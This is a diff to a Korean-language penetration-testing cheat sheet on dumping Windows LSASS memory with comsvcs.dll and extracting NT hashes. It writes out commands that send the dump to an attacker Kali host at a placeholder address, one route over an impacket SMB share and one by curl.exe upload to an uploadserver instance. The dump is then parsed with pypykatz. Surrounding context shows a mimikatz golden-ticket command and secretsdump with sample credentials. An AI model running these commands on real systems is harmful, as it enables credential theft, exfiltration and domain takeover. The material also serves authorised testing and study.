@@ -206,24 +206,79 @@ rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <PID> C:\Temp\lsass.dmp f
 Get-Item C:\Temp\lsass.dmp | Select-Object FullName,Length
 ```
 
-파일을 Kali로 옮기는 예시다. `<KALI_IP>`와 대상 Windows의 덤프 경로는 실제 값으로 바꾼다. GUI로 만든 덤프라면 화면에 표시된 경로의 파일을 복사한다.
+파일을 Kali로 옮기는 예시다. `<KALI_IP>`와 대상 Windows의 덤프 경로는 실제 값으로 바꾼다. GUI로 만든 덤프라면 화면에 표시된 경로의 파일을 복사한다. 기존 [Windows → Linux 파일 전송 치트시트](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/windows-to-linux.md)의 SMB 공유와 HTTP 업로드 방법을 LSASS 덤프에 적용한다. **한 가지 방법을 골라** 전송한 뒤 원본과 SHA-256이 같은지 확인한다.
 
 ```bash
-# Kali: 덤프 파일을 받을 SMB 공유 서버 실행 (이 터미널은 켜 둔다)
+# 방법 1 — Kali 터미널 A: 덤프 파일을 받을 SMB 공유 서버 실행 (켜 둔다)
 mkdir -p /tmp/loot
 impacket-smbserver share /tmp/loot -smb2support
 ```
 
 ```powershell
-# 대상 Windows: 다른 PowerShell에서 Kali의 공유 폴더로 복사
-Copy-Item -LiteralPath C:\Temp\lsass.dmp -Destination '\\<KALI_IP>\share\lsass.dmp'
+# 방법 1 — 대상 Windows 관리자 PowerShell: 원본 해시 확인 후 새로운 파일명으로 복사
+(Get-FileHash C:\Temp\lsass.dmp -Algorithm SHA256).Hash
+Copy-Item -LiteralPath C:\Temp\lsass.dmp -Destination '\\<KALI_IP>\share\lsass-new.dmp' -ErrorAction Stop
 ```
 
 ```bash
-# Kali: 새 터미널에서 파일 존재 확인 후 오프라인 파싱
-ls -lh /tmp/loot/lsass.dmp
-pypykatz lsa minidump /tmp/loot/lsass.dmp
-pypykatz lsa minidump /tmp/loot/lsass.dmp --json   # JSON 출력
+# 방법 1 — Kali 터미널 B: 정확한 바이트 수와 SHA-256 확인
+stat -c '%s' /tmp/loot/lsass-new.dmp
+sha256sum /tmp/loot/lsass-new.dmp
+```
+
+`Copy-Item`이 네트워크 오류를 출력했다면 파일 크기가 같아도 전송 성공으로 간주하지 않는다. 원본과 SHA-256이 다르면 그 파일을 분석하지 않는다. SMB 전송이 계속 실패하면 아래의 기존 HTTP 업로드 방법을 사용한다.
+
+```bash
+# 방법 2 — Kali 터미널 A: uploadserver 준비 후 실행 (켜 둔다)
+python3 -m venv /tmp/uploadserver-venv
+/tmp/uploadserver-venv/bin/python -m pip install uploadserver
+mkdir -p /tmp/loot-http
+cd /tmp/loot-http
+/tmp/uploadserver-venv/bin/python -m uploadserver 8000
+```
+
+```powershell
+# 방법 2 — 대상 Windows 관리자 PowerShell: Windows에 내장된 curl.exe로 업로드
+(Get-FileHash C:\Temp\lsass.dmp -Algorithm SHA256).Hash
+curl.exe -f -sS -F "files=@C:\Temp\lsass.dmp" http://<KALI_IP>:8000/upload
+if ($LASTEXITCODE -ne 0) { throw '업로드 실패' }
+```
+
+```bash
+# 방법 2 — Kali 터미널 B: 새 파일 확인
+stat -c '%s' /tmp/loot-http/lsass.dmp
+sha256sum /tmp/loot-http/lsass.dmp
+```
+
+`uploadserver`의 현재 업로드 필드 이름은 `files`다. 기존 전송 치트시트의 `WebClient.UploadFile(...)` 한 줄은 이 필드 이름을 지정하지 않으므로, 해당 서버에는 위 `curl.exe -F "files=@..."` 명령을 사용한다. 원본과 파일 크기 및 SHA-256이 일치할 때만 다음 단계로 진행한다.
+
+```bash
+# Kali 터미널 B: 선택한 전송 방법의 파일을 분석 (둘 중 하나)
+pypykatz lsa minidump /tmp/loot/lsass-new.dmp
+pypykatz lsa minidump /tmp/loot-http/lsass.dmp
+```
+
+Kali/공격 머신에서 `pypykatz: command not found`가 나오면 덤프 파일 문제가 아니라 분석 도구가 설치되지 않은 것이다. 배포판 저장소에 패키지가 있으면 아래처럼 설치한다.
+
+```bash
+# Kali/공격 머신: 패키지가 제공되는 환경에서 실행
+sudo apt update
+sudo apt install python3-pypykatz
+```
+
+패키지를 찾지 못하거나 관리자 권한이 없다면 Python 가상환경에 설치한다. 이 방법은 시스템 Python을 직접 변경하지 않는다.
+
+```bash
+python3 -m venv ~/pypykatz-venv
+~/pypykatz-venv/bin/python -m pip install pypykatz
+~/pypykatz-venv/bin/pypykatz lsa minidump /tmp/loot/lsass-new.dmp
+```
+
+```bash
+# Kali: SMB 방법을 선택했다면 새 파일 분석
+ls -lh /tmp/loot/lsass-new.dmp
+pypykatz lsa minidump /tmp/loot/lsass-new.dmp
+pypykatz lsa minidump /tmp/loot/lsass-new.dmp --json   # JSON 출력
 ```
 
 `pypykatz` 출력의 `msv` → `NT` 값은 NT 해시다. 이 값은 아래 **출력 해석 / NT 해시 크래킹** 절로 이어서 확인한다. `lsass.dmp` 파일 자체를 Hashcat에 넣는 것은 아니다.
@@ -289,10 +344,6 @@ kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-XXXXXXXXXX
 ## 원격 실행 (Linux)
 
 ```bash
-# 도메인 이름 확인 둘중 하나 선택 가능
-Get-CimInstance Win32_ComputerSystem | Select-Object Name,Domain,PartOfDomain
-whoami
-
 # impacket-secretsdump (자격증명 있을 때)
 impacket-secretsdump corp.local/Administrator:'Password1!'@<IP>
 
